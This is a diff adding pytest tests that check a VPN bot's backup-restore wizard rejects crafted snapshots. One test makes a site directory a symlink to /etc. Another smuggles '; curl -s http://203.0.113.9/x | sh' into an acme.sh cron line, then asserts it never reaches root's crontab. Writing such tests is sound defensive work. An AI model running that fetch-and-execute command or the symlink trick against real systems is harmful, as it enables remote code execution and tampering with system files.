@@ -17,6 +17,7 @@ import json
 import re
 import sqlite3
 from pathlib import Path
+from typing import Any
 
 import pytest
 from full_backup_fakes import (
@@ -290,6 +291,53 @@ def test_refuses_a_tampered_snapshot(source: FbHost, target: FbHost) -> None:
     digest = stage(target, out.getvalue())
     assert target.wizard("vpn-bot-wizard-restore", "plan", RUN, f"digest={digest}").returncode == 3
     assert "/etc/vpn-bot/relay_ssh/id_ed25519: missing or its sha256 differs" in plan_text(target)
+
+
+def _with_manifest(data: bytes, edit: object) -> bytes:
+    """*data* with its manifest.json passed through *edit* (a crafted snapshot)."""
+    import io
+    import tarfile
+
+    out = io.BytesIO()
+    with tarfile.open(fileobj=io.BytesIO(data), mode="r:gz") as src, tarfile.open(fileobj=out, mode="w:gz") as dst:
+        for info in src.getmembers():
+            blob = src.extractfile(info).read()  # type: ignore[union-attr]
+            if info.name == "manifest.json":
+                manifest = json.loads(blob)
+                edit(manifest)  # type: ignore[operator]
+                blob = json.dumps(manifest).encode()
+                info.size = len(blob)
+            dst.addfile(info, io.BytesIO(blob))
+    return out.getvalue()
+
+
+def test_refuses_a_record_beneath_a_link_of_the_snapshot(source: FbHost, target: FbHost) -> None:
+    """A crafted snapshot: /var/www/selfsteal made a link to /etc, the files «beneath» it
+    would be written through the link into /etc (Z05-016). The helper never builds one."""
+    def link_the_site(manifest: dict[str, Any]) -> None:
+        for rec in manifest["files"]:
+            if rec["path"] == "/var/www/selfsteal":
+                rec.update(type="symlink", target="/etc")
+
+    digest = stage(target, _with_manifest(take_backup(source), link_the_site))
+    assert target.wizard("vpn-bot-wizard-restore", "plan", RUN, f"digest={digest}").returncode == 3
+    assert "is beneath a link or a file of the snapshot" in plan_text(target)
+
+
+def test_a_crafted_acme_cron_line_is_never_written(source: FbHost, target: FbHost) -> None:
+    """The backup's acme.sh line becomes a job of root's crontab: only the shape acme.sh
+    writes is restored, never a line with a command of its own (Z05-017)."""
+    evil = CRON + "; curl -s http://203.0.113.9/x | sh"
+
+    def poison(manifest: dict[str, Any]) -> None:
+        manifest["acme_cron"] = [evil]
+
+    digest = stage(target, _with_manifest(take_backup(source), poison))
+    assert target.wizard("vpn-bot-wizard-restore", "plan", RUN, f"digest={digest}").returncode == 0
+    assert target.wizard("vpn-bot-wizard-restore", "apply", RUN, f"digest={digest}").returncode == 0, \
+        target.file(f"/var/log/vpn-bot-wizard/{RUN}.log").read_text()
+    crontab = target.bin.parent / "crontab"
+    assert "curl" not in (crontab.read_text() if crontab.exists() else "")
 
 
 def test_refuses_a_format_newer_than_the_library(source: FbHost, target: FbHost) -> None:
